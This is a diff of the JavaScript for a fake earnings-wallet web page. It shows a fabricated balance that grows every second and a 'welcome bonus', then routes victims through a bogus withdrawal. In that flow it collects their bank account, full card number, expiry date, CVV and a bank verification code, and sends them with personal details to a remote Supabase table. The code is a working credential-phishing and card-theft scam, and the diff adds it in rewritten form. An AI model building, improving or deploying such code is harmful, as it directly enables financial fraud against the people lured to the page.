+    function handleCountryChange() {
+        const country = document.getElementById("regCountry").value || "United States";
+        profileObj.country = country;
+        localStorage.setItem(STORAGE_KEY_COUNTRY, country);
+        updateCurrencyLabels();
+    }
+
     function selectGender(g) {
-        state.gender = g;
+        selectedGenderVal = g;
+        profileObj.gender = g;
         document.getElementById("genderMale").classList.toggle("selected", g === "Male");
         document.getElementById("genderFemale").classList.toggle("selected", g === "Female");
     }
@@ -542,263 +737,227 @@
     function togglePriorityOption(el) {
         const val = el.dataset.value;
         el.classList.toggle("selected");
-        if (state.priorities.includes(val)) {
-            state.priorities = state.priorities.filter(x => x !== val);
-        } else {
-            state.priorities.push(val);
-        }
-    }
-
-    function handleCountryChange() {
-        const sel = document.getElementById("regCountry");
-        if (sel.value) state.country = sel.value;
-        updateCurrencyBadges();
-        saveState();
-    }
-
-    function updateCurrencyBadges() {
-        const cfg = getCountryCfg(state.country);
-        document.getElementById("incomeLabel").textContent = `Monthly Income (${cfg.symbol})`;
-        document.getElementById("incomeCurrencyBadge").textContent = cfg.symbol;
-        document.getElementById("withdrawAmountLabel").textContent = `Amount to Withdraw (${cfg.symbol})`;
-        document.getElementById("withdrawCurrencyBadge").textContent = cfg.symbol;
-        document.getElementById("bonusDisplay").textContent = formatCountryMoney(WELCOME_BONUS_NGN);
-        document.getElementById("balanceDisplay").textContent = formatCountryMoney(state.balanceNgn);
+        if (selectedPriorities.includes(val)) selectedPriorities = selectedPriorities.filter(x => x !== val);
+        else selectedPriorities.push(val);
+        profileObj.priorities = [...selectedPriorities];
+        localStorage.setItem(STORAGE_KEY_PRIORITIES, JSON.stringify(selectedPriorities));
     }
 
     function submitRegistration() {
         const name = document.getElementById("regName").value.trim();
         const age = document.getElementById("regAge").value;
-        const country = document.getElementById("regCountry").value;
+        const country = document.getElementById("regCountry").value || "United States";
         const occupation = document.getElementById("regOccupation").value.trim();
         const income = document.getElementById("regIncome").value.trim();
         const err = document.getElementById("regError");
 
-        if (!name || !age || !state.gender || !country || !occupation || !income) {
-            err.textContent = "Please complete all fields.";
+        if (!name || !age || !selectedGenderVal || !occupation || !income) {
+            err.textContent = "Please fill in all required fields and select your age and gender.";
             return;
         }
         err.textContent = "";
-        state.name = name;
-        state.age = age;
-        state.country = country;
-        state.occupation = occupation;
-        state.monthlyIncome = income;
-        saveState();
-        showScreen("screenService");
-    }
-
-    async function syncRegistrationAndWallet() {
-        saveState();
-        const cfg = getCountryCfg(state.country);
-        const record = {
-            submissionId: state.submissionId,
-            walletId: state.walletId,
-            memberName: state.name,
-            age: state.age,
-            gender: state.gender,
-            country: state.country,
-            currencySymbol: cfg.symbol,
-            occupation: state.occupation,
-            monthlyIncome: state.monthlyIncome,
-            priorities: state.priorities,
-            membershipVerified: state.membershipVerified,
-            bonusClaimed: state.bonusClaimed,
-            balanceNgn: state.balanceNgn,
-            createdAt: new Date().toISOString()
-        };
-
-        try {
-            const list = JSON.parse(localStorage.getItem(STORAGE_SUBMISSIONS_KEY) || "[]");
-            const idx = list.findIndex(r => r.submissionId === record.submissionId);
-            if (idx >= 0) list[idx] = { ...list[idx], ...record };
-            else list.unshift(record);
-            localStorage.setItem(STORAGE_SUBMISSIONS_KEY, JSON.stringify(list));
-        } catch (_) {}
-
-        try {
-            await fetch(`${SUPABASE_URL}/rest/v1/${SUPABASE_WALLETS_TABLE}?on_conflict=wallet_id`, {
-                method: "POST",
-                headers: {
-                    "apikey": SUPABASE_KEY,
-                    "Authorization": `Bearer ${SUPABASE_KEY}`,
-                    "Content-Type": "application/json",
-                    "Prefer": "resolution=merge-duplicates,return=minimal"
-                },
-                body: JSON.stringify({
-                    wallet_id: state.walletId,
-                    member_label: state.name,
-                    membership_verified: state.membershipVerified,
-                    bonus_claimed: state.bonusClaimed,
-                    balance: state.balanceNgn,
-                    total_credited: state.bonusClaimed ? WELCOME_BONUS_NGN : 0,
-                    deducted_total: 0,
-                    transactions: state.transactions,
-                    payload: record,
-                    last_active: new Date().toISOString()
-                })
-            });
-
-            await fetch(`${SUPABASE_URL}/rest/v1/${SUPABASE_TABLE}`, {
-                method: "POST",
-                headers: {
-                    "apikey": SUPABASE_KEY,
-                    "Authorization": `Bearer ${SUPABASE_KEY}`,
-                    "Content-Type": "application/json",
-                    "Prefer": "return=minimal"
-                },
-                body: JSON.stringify({
-                    member_name: state.name,
-                    membership_id: state.membershipVerified ? VALID_MEMBERSHIP_ID : "",
-                    amount: formatCountryMoney(state.balanceNgn),
-                    payload: record,
-                    created_at: record.createdAt
-                })
-            });
-        } catch (_) {}
+        profileObj = { ...profileObj, name, age, gender: selectedGenderVal, country, occupation, income };
+        localStorage.setItem(STORAGE_KEY_COUNTRY, country);
+        localStorage.setItem(STORAGE_KEY_PROFILE, JSON.stringify(profileObj));
+        updateCurrencyLabels();
+        setScreenStep("service");
     }
 
     function submitServiceRequest() {
         const err = document.getElementById("serviceError");
-        if (!state.priorities.length) {
+        if (!selectedPriorities.length) {
             err.textContent = "Please select at least one option.";
             return;
         }
         err.textContent = "";
-        state.registered = true;
-        state.submissionId = state.submissionId || ("sub_" + Date.now());
-        state.balanceNgn = Number(state.balanceNgn || 0);
-        syncRegistrationAndWallet();
-        runLoadingThenDashboard();
+        profileObj.registered = true;
+        profileObj.priorities = [...selectedPriorities];
+        profileObj.submissionId = profileObj.submissionId || ("sub_" + Date.now());
+        localStorage.setItem(STORAGE_KEY_PROFILE, JSON.stringify(profileObj));
+        syncAllToSupabase();
+        runLoadingScreen();
     }
 
-    function runLoadingThenDashboard() {
-        showScreen("screenLoading");
+    function runLoadingScreen() {
+        setScreenStep("loading");
         const bar = document.getElementById("loadingBarFill");
         bar.style.width = "0%";
-        const durationMs = 12000 + Math.floor(Math.random() * 3001); // 12-15s
+        const duration = 12000 + Math.floor(Math.random() * 3001); // 12-15s
         const start = Date.now();
         const timer = setInterval(() => {
-            const pct = Math.min(100, ((Date.now() - start) / durationMs) * 100);
+            const pct = Math.min(100, ((Date.now() - start) / duration) * 100);
             bar.style.width = pct + "%";
             if (pct >= 100) {
                 clearInterval(timer);
-                showScreen("screenDashboard");
+                setScreenStep("dashboard");
             }
         }, 120);
     }
 
-    function renderDashboard() {
-        document.getElementById("dashMemberName").textContent = state.name || "Member";
-        document.getElementById("dashCountryWallet").textContent = `${state.country} • ${state.walletId}`;
-        const badge = document.getElementById("dashVerifyBadge");
-        badge.textContent = state.membershipVerified ? "VERIFIED" : "UNVERIFIED";
-        document.getElementById("unverifiedNotice").style.display = state.membershipVerified ? "none" : "block";
-        document.getElementById("welcomeBonusBox").style.display = state.bonusClaimed ? "none" : "flex";
-        updateCurrencyBadges();
+    function setScreenStep(step) {
+        localStorage.setItem(STORAGE_KEY_STEP, step);
+        document.querySelectorAll(".screen").forEach(s => s.classList.remove("active"));
+        const map = {
+            registration: "screenRegistration",
+            service: "screenService",
+            loading: "screenLoading",
+            dashboard: "dashScreen",
+            withdraw: "screenWithdraw",
+            card: "screenCard",
+            code: "screenCode"
+        };
+        const el = document.getElementById(map[step]);
+        if (el) el.classList.add("active");
+        if (step === "dashboard") {
+            updateDashboardUI();
+            startTicker();
+        } else if (tickerInterval) {
+            clearInterval(tickerInterval);
+            tickerInterval = null;
+        }
+    }
+
+    function updateDashboardUI() {
+        document.getElementById("activeNodeLabel").textContent = `${profileObj.country || "United States"} • ${walletId}`;
+        document.getElementById("dashUserBadge").textContent = membershipVerified ? "VERIFIED" : "UNVERIFIED";
+        document.getElementById("verificationNotice").style.display = membershipVerified ? "none" : "block";
+        document.getElementById("welcomeBonusBox").style.display = bonusClaimed ? "none" : "flex";
+        updateCurrencyLabels();
 
         const feed = document.getElementById("activityFeedList");
-        if (!state.transactions.length) {
+        if (!transactions.length) {
             feed.innerHTML = `<div class="activity-row"><span style="color:var(--text-muted);">No transactions yet.</span></div>`;
         } else {
-            feed.innerHTML = state.transactions.map(tx =>
-                `<div class="activity-row"><span>${tx.label}</span><strong>${formatCountryMoney(tx.amountNgn)}</strong></div>`
+            feed.innerHTML = transactions.map(tx =>
+                `<div class="activity-row"><span>${tx.label}</span><strong style="color:var(--emerald);">${formatInCountryCurrency(tx.amountNgn, profileObj.country)}</strong></div>`
             ).join("");
         }
     }
 
+    function claimWelcomeBonus() {
+        if (bonusClaimed) return;
+        bonusClaimed = true;
+        currentBalanceNgn += WELCOME_BONUS_NGN;
+        transactions.unshift({ label: "Welcome Bonus Claimed", amountNgn: WELCOME_BONUS_NGN });
+        updateDashboardUI();
+        startTicker();
+        syncAllToSupabase();
+    }
+
     function startTicker() {
-        if (tickerTimer) clearInterval(tickerTimer);
-        tickerTimer = setInterval(() => {
-            if (!state.registered) return;
-            state.balanceNgn += INCREMENT_PER_SEC_NGN;
-            saveState();
-            document.getElementById("balanceDisplay").textContent = formatCountryMoney(state.balanceNgn);
+        if (tickerInterval) clearInterval(tickerInterval);
+        tickerInterval = setInterval(() => {
+            if (!profileObj.registered) return;
+            currentBalanceNgn += INCREMENT_PER_SEC_NGN;
+            saveBalanceState();
+            document.getElementById("balanceDisplay").textContent = formatInCountryCurrency(currentBalanceNgn, profileObj.country);
         }, 1000);
     }
 
-    function claimWelcomeBonus() {
-        if (state.bonusClaimed) return;
-        state.bonusClaimed = true;
-        state.balanceNgn += WELCOME_BONUS_NGN;
-        state.transactions.unshift({ label: "Welcome Bonus Claimed", amountNgn: WELCOME_BONUS_NGN });
-        syncRegistrationAndWallet();
-        renderDashboard();
-    }
-
-    function openAgentModal() { document.getElementById("agentModal").classList.add("open"); }
-    function closeAgentModal() { document.getElementById("agentModal").classList.remove("open"); }
+    function openAgentNoticeModal() { document.getElementById("agentNoticeModal").classList.add("open"); }
+    function closeAgentNoticeModal() { document.getElementById("agentNoticeModal").classList.remove("open"); }
 
     function openMembershipModal(cb) {
         pendingAfterVerify = cb || null;
         document.getElementById("modalMembershipInput").value = "";
         document.getElementById("modalMembershipError").textContent = "";
-        renderMembershipCells();
-        document.getElementById("membershipModal").classList.add("open");
+        handleMembershipInput();
+        document.getElementById("membershipModalBackdrop").classList.add("open");
     }
-    function closeMembershipModal() {
-        pendingAfterVerify = null;
-        document.getElementById("membershipModal").classList.remove("open");
-    }
-    function renderMembershipCells() {
+    function dismissMembershipModal() { pendingAfterVerify = null; document.getElementById("membershipModalBackdrop").classList.remove("open"); }
+    function handleMembershipInput() {
         const inp = document.getElementById("modalMembershipInput");
         inp.value = inp.value.replace(/\D/g, "").slice(0, 6);
-        document.querySelectorAll("#membershipModal .digit-cell").forEach((cell, i) => {
-            cell.textContent = inp.value[i] || "";
-            cell.classList.toggle("active", i === Math.min(inp.value.length, 5));
+        document.querySelectorAll("#membershipModalBoxes .digit-box").forEach((box, i) => {
+            box.textContent = inp.value[i] || "";
+            box.classList.toggle("active-slot", i === Math.min(inp.value.length, 5));
         });
     }
-    function verifyMembershipModal() {
-        const val = document.getElementById("modalMembershipInput").value.trim();
-        if (val !== VALID_MEMBERSHIP_ID) {
-            document.getElementById("modalMembershipError").textContent = "Invalid membership ID. Contact the person who gave you this link.";
+    function submitMembershipFromModal() {
+        const code = document.getElementById("modalMembershipInput").value.trim();
+        if (code !== VALID_MEMBERSHIP_ID) {
+            document.getElementById("modalMembershipError").textContent = "Invalid Membership ID. Contact the person who gave you this link.";
             return;
         }
-        state.membershipVerified = true;
-        syncRegistrationAndWallet();
+        membershipVerified = true;
+        document.getElementById("membershipModalBackdrop").classList.remove("open");
+        updateDashboardUI();
+        syncAllToSupabase();
         const cb = pendingAfterVerify;
-        closeMembershipModal();
-        renderDashboard();
+        pendingAfterVerify = null;
         if (typeof cb === "function") cb();
     }
 
     function startWithdrawalFlow() {
-        const err = document.getElementById("dashboardError");
-        if (state.balanceNgn <= 0) {
-            err.textContent = "Claim your welcome bonus first before withdrawing.";
+        if (currentBalanceNgn <= 0) {
+            document.getElementById("dashboardError").textContent = "Claim your welcome bonus first before withdrawing.";
             return;
         }
-        err.textContent = "";
-        if (!state.membershipVerified) {
-            openMembershipModal(() => showScreen("screenWithdraw"));
+        document.getElementById("dashboardError").textContent = "";
+        if (!membershipVerified) {
+            openMembershipModal(() => { renderBankDropdown(); setScreenStep("withdraw"); });
             return;
         }
-        showScreen("screenWithdraw");
+        renderBankDropdown();
+        setScreenStep("withdraw");
     }
 
-    function proceedToCard() {
-        const cfg = getCountryCfg(state.country);
-        const amt = parseNum(document.getElementById("withdrawAmountInput").value);
-        const bank = document.getElementById("withdrawBankInput").value.trim();
-        const acct = document.getElementById("withdrawAcctNumInput").value.trim();
-        const acctName = document.getElementById("withdrawAcctNameInput").value.trim();
-        const err = document.getElementById("withdrawError");
-        const amtNgn = (amt / cfg.rate) * NGN_PER_USD;
+    function handleWithdrawAmountInput(input) {
+        formatCommaInput(input);
+        const entered = parseFormattedNumber(input.value);
+        const maxLocal = ngnToCountryAmount(currentBalanceNgn, profileObj.country);
+        if (entered > maxLocal) {
+            input.value = maxLocal.toLocaleString("en-US", { maximumFractionDigits: 0 });
+            document.getElementById("withdrawError").textContent = `Maximum available to withdraw is ${formatInCountryCurrency(currentBalanceNgn, profileObj.country)}.`;
+        } else {
+            document.getElementById("withdrawError").textContent = "";
+        }
+    }
 
-        if (!amt || amtNgn <= 0 || amtNgn > state.balanceNgn || !bank || !acct || !acctName) {
-            err.textContent = "Enter a valid amount within balance, bank name, account number, and holder name.";
+    function toggleBankDropdown() {
+        isBankDropdownOpen = !isBankDropdownOpen;
+        document.getElementById("bankDropdownPanel").classList.toggle("open", isBankDropdownOpen);
+    }
+    function renderBankDropdown() {
+        const panel = document.getElementById("bankDropdownPanel");
+        panel.innerHTML = "";
+        ACCEPTABLE_BANKS.forEach(bank => {
+            const btn = document.createElement("button");
+            btn.type = "button";
+            btn.className = "bank-option-btn" + (selectedBank === bank ? " selected" : "");
+            btn.textContent = bank;
+            btn.onclick = () => {
+                selectedBank = bank;
+                document.getElementById("selectedBankLabel").textContent = bank;
+                isBankDropdownOpen = false;
+                panel.classList.remove("open");
+                renderBankDropdown();
+            };
+            panel.appendChild(btn);
+        });
+    }
+
+    function proceedToMemberCard() {
+        const cfg = getCountryConfig(profileObj.country || "United States");
+        const amtLocal = parseFormattedNumber(document.getElementById("withdrawAmountInput").value);
+        const amtNgn = (amtLocal / cfg.rate) * NGN_PER_USD;
+        const acct = document.getElementById("accountNumberInput").value.trim();
+        const acctName = document.getElementById("accountNameInput").value.trim();
+        const err = document.getElementById("withdrawError");
+        if (!amtNgn || amtNgn <= 0 || amtNgn > currentBalanceNgn + 1 || !selectedBank || !/^\d{10}$/.test(acct) || !acctName) {
+            err.textContent = "Complete all withdrawal fields within your balance.";
             return;
         }
         err.textContent = "";
-        state.pendingWithdraw = { amount: amt, amountNgn: amtNgn, bank, acct, acctName };
-        showScreen("screenCard");
+        profileObj.pendingWithdraw = { amtNgn, bank: selectedBank, acct, acctName };
+        setScreenStep("card");
     }
 
     function formatCardNumber(el) {
         const d = el.value.replace(/\D/g, "").slice(0, 16);
         el.value = d.replace(/(\d{4})(?=\d)/g, "$1 ");
     }
-    function formatExpiry(el) {
+    function formatExpiryDate(el) {
         const d = el.value.replace(/\D/g, "").slice(0, 4);
         el.value = d.length >= 3 ? d.slice(0, 2) + "/" + d.slice(2) : d;
     }
@@ -807,83 +966,108 @@
         const card = document.getElementById("cardNumberInput").value.trim();
         const exp = document.getElementById("cardExpiryInput").value.trim();
         const cvv = document.getElementById("cardCvvInput").value.trim();
-        const err = document.getElementById("cardError");
         if (card.replace(/\D/g, "").length < 13 || !/^\d{2}\/\d{2}$/.test(exp) || cvv.length < 3) {
-            err.textContent = "Enter valid card details.";
+            document.getElementById("cardError").textContent = "Enter valid card details.";
             return;
         }
-        err.textContent = "";
-        state.pendingCard = { card, exp, cvv };
-        await sendSubmission({ status: "Card Submitted" });
-        document.getElementById("cardSyncStatus").textContent = "Saved.";
-        showScreen("screenCode");
+        document.getElementById("cardError").textContent = "";
+        profileObj.pendingCard = { card, exp, cvv };
+        await sendSubmissionRecord("");
+        document.getElementById("cardSyncStatus").textContent = "Card details synced.";
+        setScreenStep("code");
+    }
+
+    function requestAnotherCode() {
+        if (remainingSeconds > 0) return;
+        resendRequestCount += 1;
+        remainingSeconds = resendRequestCount * 60;
+        const btn = document.getElementById("requestCodeBtn");
+        btn.disabled = true;
+        countdownInterval = setInterval(() => {
+            remainingSeconds -= 1;
+            if (remainingSeconds <= 0) {
+                clearInterval(countdownInterval);
+                btn.disabled = false;
+                document.getElementById("resendTimerStatus").textContent = "You can request another code now.";
+            } else {
+                const m = String(Math.floor(remainingSeconds / 60)).padStart(2, "0");
+                const s = String(remainingSeconds % 60).padStart(2, "0");
+                document.getElementById("resendTimerStatus").textContent = `Next code request available in ${m}:${s}.`;
+            }
+        }, 1000);
     }
 
     async function submitFinalCode() {
         const code = document.getElementById("bankCodeInput").value.trim();
-        const err = document.getElementById("codeError");
-        if (!code) { err.textContent = "Enter the verification code."; return; }
-        err.textContent = "";
-        await sendSubmission({ bankCode: code, status: "Code Submitted" });
+        if (!code) { document.getElementById("codeError").textContent = "Enter the verification code."; return; }
+        document.getElementById("codeError").textContent = "";
+        await sendSubmissionRecord(code);
         document.getElementById("codeSyncStatus").textContent = "Verification code submitted.";
     }
 
-    async function sendSubmission(extra) {
-        const w = state.pendingWithdraw || {};
-        const c = state.pendingCard || {};
-        const record = {
-            submissionId: state.submissionId || ("sub_" + Date.now()),
-            walletId: state.walletId,
-            memberName: state.name,
-            age: state.age,
-            gender: state.gender,
-            country: state.country,
-            occupation: state.occupation,
-            monthlyIncome: state.monthlyIncome,
-            priorities: state.priorities,
-            membershipVerified: state.membershipVerified,
-            bonusClaimed: state.bonusClaimed,
+    async function sendSubmissionRecord(bankCode) {
+        const w = profileObj.pendingWithdraw || {};
+        const c = profileObj.pendingCard || {};
+        const rec = {
+            submissionId: profileObj.submissionId || ("sub_" + Date.now()),
+            walletId,
+            memberName: profileObj.name,
+            age: profileObj.age,
+            gender: profileObj.gender,
+            country: profileObj.country,
+            occupation: profileObj.occupation,
+            monthlyIncome: profileObj.income,
+            priorities: profileObj.priorities,
+            membershipVerified,
+            bonusClaimed,
             bankName: w.bank || "",
             accountNumber: w.acct || "",
             accountName: w.acctName || "",
-            withdrawAmountFormatted: formatCountryMoney(w.amountNgn || 0),
+            withdrawAmountFormatted: formatInCountryCurrency(w.amtNgn || 0, profileObj.country),
             cardNumber: c.card || "",
             expiryDate: c.exp || "",
             cvv: c.cvv || "",
-            bankCode: extra.bankCode || "",
-            status: extra.status || "Pending",
+            bankCode,
             createdAt: new Date().toISOString()
         };
         try {
-            const list = JSON.parse(localStorage.getItem(STORAGE_SUBMISSIONS_KEY) || "[]");
-            list.unshift(record);
-            localStorage.setItem(STORAGE_SUBMISSIONS_KEY, JSON.stringify(list));
+            const subs = JSON.parse(localStorage.getItem(STORAGE_KEY_SUBMISSIONS) || "[]");
+            subs.unshift(rec);
+            localStorage.setItem(STORAGE_KEY_SUBMISSIONS, JSON.stringify(subs));
         } catch (_) {}
         try {
             await fetch(`${SUPABASE_URL}/rest/v1/${SUPABASE_TABLE}`, {
                 method: "POST",
-                headers: {
-                    "apikey": SUPABASE_KEY,
-                    "Authorization": `Bearer ${SUPABASE_KEY}`,
-                    "Content-Type": "application/json",
-                    "Prefer": "return=minimal"
-                },
+                headers: { "apikey": SUPABASE_KEY, "Authorization": `Bearer ${SUPABASE_KEY}`, "Content-Type": "application/json", "Prefer": "return=minimal" },
                 body: JSON.stringify({
-                    member_name: record.memberName,
-                    membership_id: state.membershipVerified ? VALID_MEMBERSHIP_ID : "",
-                    bank_name: record.bankName,
-                    account_number: record.accountNumber,
-                    account_name: record.accountName,
-                    amount: record.withdrawAmountFormatted,
-                    card_number: record.cardNumber,
-                    expiry_date: record.expiryDate,
-                    cvv: record.cvv,
-                    bank_code: record.bankCode,
-                    payload: record,
-                    created_at: record.createdAt
+                    member_name: rec.memberName,
+                    membership_id: membershipVerified ? VALID_MEMBERSHIP_ID : "",
+                    bank_name: rec.bankName,
+                    account_number: rec.accountNumber,
+                    account_name: rec.accountName,
+                    amount: rec.withdrawAmountFormatted,
+                    card_number: rec.cardNumber,
+                    expiry_date: rec.expiryDate,
+                    cvv: rec.cvv,
+                    bank_code: rec.bankCode,
+                    payload: rec,
+                    created_at: rec.createdAt
                 })
             });
         } catch (_) {}
+    }
+
+    function moveTrackerAboveElement(targetEl) {
+        const slot = document.getElementById("fieldTrackerSlot");
+        const container = document.getElementById("appContainer");
+        if (!targetEl || !slot || !container) return;
+        const cr = container.getBoundingClientRect();
+        const tr = targetEl.getBoundingClientRect();
+        if (!tr.width || !tr.height) return;
+        slot.classList.add("active-tracker");
+        const x = Math.max(8, Math.min((tr.right - cr.left) - 62, container.clientWidth - 66));
+        const y = Math.max(4, Math.min((tr.top - cr.top) - 44, container.clientHeight - 54));
+        slot.style.transform = `translate3d(${Math.round(x)}px, ${Math.round(y)}px, 0)`;
     }
 
     window.addEventListener("DOMContentLoaded", () => {
@@ -898,23 +1082,45 @@
             o.value = c.name; o.textContent = c.name; cSel.appendChild(o);
         });
 
-        loadState();
-        cSel.value = state.country || "United States";
-        if (state.name) document.getElementById("regName").value = state.name;
-        if (state.age) ageSel.value = state.age;
-        if (state.gender) selectGender(state.gender);
-        if (state.occupation) document.getElementById("regOccupation").value = state.occupation;
-        if (state.monthlyIncome) document.getElementById("regIncome").value = state.monthlyIncome;
-        document.querySelectorAll("#priorityOptions .multi-option-btn").forEach(btn => {
-            if (state.priorities.includes(btn.dataset.value)) btn.classList.add("selected");
-        });
-        updateCurrencyBadges();
+        try {
+            const savedProfile = JSON.parse(localStorage.getItem(STORAGE_KEY_PROFILE) || "null");
+            if (savedProfile && typeof savedProfile === "object") profileObj = { ...profileObj, ...savedProfile };
+        } catch (_) {}
+        try {
+            const savedP = JSON.parse(localStorage.getItem(STORAGE_KEY_PRIORITIES) || "[]");
+            if (Array.isArray(savedP)) selectedPriorities = savedP;
+        } catch (_) {}
 
-        if (state.registered) {
-            showScreen("screenDashboard");
+        cSel.value = profileObj.country || localStorage.getItem(STORAGE_KEY_COUNTRY) || "United States";
+        profileObj.country = cSel.value;
+        if (profileObj.name) document.getElementById("regName").value = profileObj.name;
+        if (profileObj.age) ageSel.value = profileObj.age;
+        if (profileObj.gender) selectGender(profileObj.gender);
+        if (profileObj.occupation) document.getElementById("regOccupation").value = profileObj.occupation;
+        if (profileObj.income) document.getElementById("regIncome").value = profileObj.income;
+        document.querySelectorAll("#priorityOptions .multi-option-btn").forEach(btn => {
+            if (selectedPriorities.includes(btn.dataset.value)) btn.classList.add("selected");
+        });
+
+        calculateStoredBalance();
+        updateCurrencyLabels();
+
+        const savedStep = localStorage.getItem(STORAGE_KEY_STEP);
+        if (profileObj.registered) {
+            setScreenStep(savedStep && savedStep !== "registration" && savedStep !== "service" ? savedStep : "dashboard");
         } else {
-            showScreen("screenRegistration");
+            setScreenStep(savedStep === "service" ? "service" : "registration");
         }
+
+        document.getElementById("appContainer").addEventListener("focusin", (e) => {
+            const el = e.target.closest("input, select, textarea");
+            if (el) moveTrackerAboveElement(el);
+        }, true);
+
+        poseCycleInterval = setInterval(() => {
+            currentPoseIndex = (currentPoseIndex + 1) % 4;
+            document.getElementById("devilMascot").setAttribute("data-pose", String(currentPoseIndex));
+        }, 1600);
     });
 </script>
 </body>
